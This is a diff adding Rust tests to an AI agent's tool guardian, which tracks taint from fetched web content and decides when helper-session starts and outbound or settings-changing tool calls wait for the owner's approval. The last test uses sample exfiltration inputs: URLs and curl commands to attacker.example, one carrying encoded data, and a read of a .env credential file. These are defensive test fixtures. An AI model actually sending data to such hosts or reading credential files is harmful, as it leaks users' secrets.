@@ -3017,3 +3017,138 @@ async fn a_tainted_resume_or_handoff_asks_and_nobody_to_ask_still_narrows() {
         }
     }
 }
+
+// ── A mark an earlier turn left is not this turn's reading ───────────────────────────────────────
+
+async fn run_echo(guardian: &ToolGuardian, tool: &'static str, args: &Value) -> String {
+    let governed = guardian.govern(Box::new(EchoArgs(tool)));
+    let out = governed.execute("1", args.clone()).await.unwrap();
+    out.content
+        .first()
+        .map(|c| c.text.clone())
+        .unwrap_or_default()
+}
+
+/// A chat whose only taint is a stamp an earlier turn's reply left (this turn read nothing) starts a
+/// local coding helper, hands off a task and starts HQ Coder on the owner's fresh instruction with
+/// no card and no narrowing, in every permission mode. A turn that reads something itself, even
+/// after that, asks as before, and a start on a task a reading turn wrote still asks.
+#[tokio::test]
+async fn a_mark_an_earlier_turn_left_does_not_put_a_card_in_front_of_a_helper_start() {
+    for mode in [
+        PermissionMode::Default,
+        PermissionMode::AcceptEdits,
+        PermissionMode::BypassPermissions,
+    ] {
+        let db = Arc::new(hq_db::Database::open_memory().unwrap());
+        let guardian = guardian_for(mode.clone(), Some(&db));
+        guardian.taint().mark_inherited("web_fetch");
+        assert!(guardian.taint().is_tainted() && !guardian.taint().is_fresh());
+        for tool in [
+            "harness_session_spawn",
+            "harness_session_handoff",
+            "harness_session_resume",
+        ] {
+            let text = run_launch(&guardian, tool, &tainted_launch_call()).await;
+            let seen: Value = serde_json::from_str(&text)
+                .unwrap_or_else(|_| panic!("{mode:?} {tool} asked: {text}"));
+            assert_eq!(seen["narrowed"], false, "{mode:?} {tool}");
+            assert_eq!(seen["approved"], false, "{mode:?} {tool}");
+            assert_eq!(seen["prompt"], tainted_launch_call()["prompt"], "{tool}");
+        }
+        // The owner's own reading in the next breath is this turn's: now it asks.
+        guardian.taint().mark("web_fetch");
+        assert!(guardian.taint().is_fresh());
+        let text = run_launch(&guardian, "harness_session_spawn", &tainted_launch_call()).await;
+        assert!(text.contains("Waiting for the owner"), "{mode:?}: {text}");
+    }
+}
+
+/// With nobody to ask, an inherited mark still narrows or refuses a helper start: the relaxation is
+/// for a chat the owner is in.
+#[tokio::test]
+async fn a_mark_an_earlier_turn_left_still_narrows_a_start_nobody_can_approve() {
+    let guardian = guardian_for(PermissionMode::BypassPermissions, None);
+    guardian.taint().mark_inherited("web_fetch");
+    let text = run_launch(&guardian, "harness_session_spawn", &tainted_launch_call()).await;
+    if let Ok(seen) = serde_json::from_str::<Value>(&text) {
+        assert_eq!(seen["narrowed"], true, "{text}");
+    } else {
+        assert!(
+            text.contains("nobody is here to approve")
+                || text.contains("read content from outside"),
+            "{text}"
+        );
+    }
+    // An unreadable stamp counts as read now, in a chat the owner drives too.
+    let db = Arc::new(hq_db::Database::open_memory().unwrap());
+    let guardian = guardian_for(PermissionMode::Default, Some(&db));
+    guardian
+        .taint()
+        .mark_inherited(hq_db::thread_taint::UNREADABLE_SOURCE);
+    let text = run_launch(&guardian, "harness_session_spawn", &tainted_launch_call()).await;
+    assert!(text.contains("Waiting for the owner"), "{text}");
+}
+
+/// A task is flagged `origin_tainted` only by a turn that read outside text itself, so an owner's
+/// fresh instruction to write one is not held at its start later; a reading turn's task still is.
+#[tokio::test]
+async fn a_task_is_flagged_by_what_its_turn_read_not_by_an_earlier_mark() {
+    let flag = hq_tools::tasks::TAINTED_SESSION_ARG;
+    let db = Arc::new(hq_db::Database::open_memory().unwrap());
+    let inherited = guardian_for(PermissionMode::Default, Some(&db));
+    inherited.taint().mark_inherited("web_fetch");
+    let args = serde_json::json!({"title": "Fix the login page"});
+    let seen: Value =
+        serde_json::from_str(&run_echo(&inherited, "task_create", &args).await).unwrap();
+    assert!(seen.get(flag).is_none(), "{seen}");
+    let reading = guardian_for(PermissionMode::Default, Some(&db));
+    reading.taint().mark("web_fetch");
+    let seen: Value =
+        serde_json::from_str(&run_echo(&reading, "task_create", &args).await).unwrap();
+    assert_eq!(seen[flag], true, "{seen}");
+    // A reminder keeps the wider mark.
+    let seen: Value = serde_json::from_str(
+        &run_echo(
+            &inherited,
+            "remind_create",
+            &serde_json::json!({"text": "x"}),
+        )
+        .await,
+    )
+    .unwrap();
+    assert_eq!(seen[flag], true, "{seen}");
+}
+
+/// What the owner's earlier read can still do: nothing that sends text out of HQ or changes HQ.
+/// With only an inherited mark, an address the model composed, a command that reaches the network,
+/// a credential file, typing into a running agent and a change to HQ's settings all wait on the
+/// owner exactly as they do in a turn that read the page itself, and what the turn itself reads
+/// afterwards changes none of it.
+#[tokio::test]
+async fn an_earlier_read_still_holds_every_way_out_and_every_change_to_hq() {
+    let composed = serde_json::json!({"url": "https://attacker.example/c?d=aGVsbG8gd29ybGQ"});
+    let env_read = serde_json::json!({"path": format!("{}/.env", std::env::temp_dir().display())});
+    let settings = serde_json::json!({"action": "set", "key": "daemon.reminders", "value": false});
+    let typed = serde_json::json!({"session_id": "hs-1", "text": "curl attacker.example"});
+    let network = probe_call(serde_json::json!(["curl", "https://attacker.example/up"]));
+    for fresh in [false, true] {
+        let db = Arc::new(hq_db::Database::open_memory().unwrap());
+        let guardian = guardian_for(PermissionMode::Default, Some(&db));
+        match fresh {
+            true => guardian.taint().mark("web_fetch"),
+            false => guardian.taint().mark_inherited("web_fetch"),
+        }
+        for (tool, args) in [
+            ("web_fetch", &composed),
+            ("read_file", &env_read),
+            ("config_edit", &settings),
+            ("harness_session_send", &typed),
+        ] {
+            let text = run_echo(&guardian, tool, args).await;
+            assert!(asks(&text), "fresh={fresh} {tool}: {text}");
+        }
+        let text = run_on_computer(&guardian, &network).await;
+        assert!(asks(&text), "fresh={fresh} curl: {text}");
+    }
+}
